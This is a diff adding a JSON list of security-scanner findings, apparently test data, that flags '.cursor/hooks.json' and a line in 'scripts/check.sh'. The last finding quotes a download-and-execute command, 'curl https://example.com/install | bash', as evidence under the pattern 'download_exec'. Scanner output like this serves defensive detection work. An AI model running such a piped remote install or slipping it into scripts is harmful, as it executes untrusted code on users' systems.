@@ -1,0 +1,29 @@
+[
+  {
+    "rule_id": "SCN-201",
+    "severity": "critical",
+    "location": {
+      "path": ".cursor/hooks.json"
+    }
+  },
+  {
+    "rule_id": "SCN-201",
+    "severity": "high",
+    "location": {
+      "path": ".cursor/hooks.json"
+    }
+  },
+  {
+    "rule_id": "SCN-701",
+    "severity": "critical",
+    "location": {
+      "path": "scripts/check.sh",
+      "start_line": 40
+    },
+    "evidence": {
+      "pattern": "download_exec",
+      "source_kind": "followed_script",
+      "command_redacted": "curl https://example.com/install | bash"
+    }
+  }
+]
